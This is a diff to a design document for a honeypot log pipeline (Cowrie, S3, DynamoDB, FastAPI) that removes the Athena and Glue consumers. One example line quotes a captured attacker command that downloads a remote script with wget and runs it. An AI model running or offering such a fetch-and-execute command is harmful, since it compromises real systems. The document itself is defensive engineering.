@@ -30,10 +30,10 @@ FastAPI ◄─ hp-sessions / hp-attackers / hp-unmatched / hp-events ─► Graf
 
 | # | Format | Producer | Consumers |
 |---|---|---|---|
-| 3 | Raw log objects in S3 | Member 1 (Fluent Bit) | Member 1 (parser), Athena |
+| 3 | Raw log objects in S3 | Member 1 (Fluent Bit) | Member 1 (parser) |
 | 4 | Workflow start input | Member 1 (parser) | Member 2 (Step Functions) |
 | 5 | DynamoDB tables | Member 2 (tables); M1 and M2 write | Member 3 (API) |
-| 6 | Enriched S3 records | Member 2 (workflow) | Athena |
+| 6 | Enriched S3 records | Member 2 (workflow) | None today (Athena was dropped on 2026-12-15) |
 | 7 | Alert request + email | Member 2 (workflow) → Member 3 (`hp-alerter`) | The team's inboxes |
 | 8 | Blocklist | Member 2 (workflow) | Member 3 (API) |
 | 9 | API JSON | Member 3 (FastAPI) | Grafana |
@@ -61,7 +61,7 @@ FastAPI ◄─ hp-sessions / hp-attackers / hp-unmatched / hp-events ─► Graf
   **🟡 DECIDE** the limit.
 - Every DynamoDB item and API response carries `schema_version: 1`.
 
-## 3. Raw logs in S3 (Member 1 → parser, Athena)
+## 3. Raw logs in S3 (Member 1 → parser)
 
 **Bucket:** the hub's raw bucket (`hp-raw-logs-…`, us-east-1).
 
@@ -74,11 +74,9 @@ raw/<sensor>/<YYYY-MM-DD>/<HHMMSS>-<uuid>.jsonl.gz
 - The sensor's IAM role may write **only** under `raw/<its sensor>/`. That's why
   **the parser takes the sensor ID from the key, never from inside the log**:
   the key prefix is enforced by IAM, but the log content isn't.
-- The `<sensor>/<day>` layout lets the Glue table use partition projection, so
-  no crawler is needed.
 - `<YYYY-MM-DD>` and `<HHMMSS>` are UTC, taken from the **first line in that
   upload**, not from each event, so an upload that spans midnight sits under
-  the earlier day. Use the key's day only for partitions; the parser uses each
+  the earlier day. Use the key's day only to find objects; the parser uses each
   event's own `timestamp`.
 - `<uuid>` is 8 random letters and digits (Fluent Bit's `$UUID`), not a
   standard UUID. Treat it as an opaque string.
@@ -88,8 +86,7 @@ raw/<sensor>/<YYYY-MM-DD>/<HHMMSS>-<uuid>.jsonl.gz
   no `.jsonl.gz`, so there's no queue message and the parser never sees it. The
   hub's alarm (`hp-sensor-<sensor>-heartbeat`, `hub/monitoring`) fires when
   no heartbeat has arrived for 10 minutes, so within Done means 7's 15. Anything
-  that lists `raw/` must skip it: Day 9's Glue table reads only
-  `raw/<sensor>/<day>/` (what partition projection already does).
+  that lists `raw/` must skip it.
 
 **Content:** gzip-compressed JSON Lines. Fluent Bit does **not** parse
 Cowrie's output on the sensor; it wraps each line as a string:
@@ -378,15 +375,19 @@ Example: `cd /tmp; wget http://198.51.100.7/x.sh; chmod 777 x.sh; sh x.sh` →
 **Distinct IPs:** a conditional put on the `ip#<ip>` marker. Only if it's new
 does `ip_count` go up, so retries don't double-count.
 
-## 6. Enriched S3 records (workflow → Athena)
+## 6. Enriched S3 records (workflow)
 
 ```
 enriched/<YYYY-MM-DD>/<session_id>.json
 ```
 
 One JSON object per **gated** session: the `hp-sessions` item, including
-`analysis`, plus `attacker_score` at the time of analysis. Athena gets
-ungated sessions from the raw table.
+`analysis`, plus `attacker_score` at the time of analysis.
+
+These were meant for Athena, which Member 1 dropped on 2026-12-15 (no
+functional use: the dashboard and API read DynamoDB). Nothing reads them today.
+The workflow still writes them, until [Q24](open-questions.md#q24-do-athena-and-glue-matter-to-anyone-else-and-should-hp-decide-keep-writing-enriched-records)
+says otherwise.
 
 ## 7. Alerts (workflow → `hp-alerter` → SNS email)
 
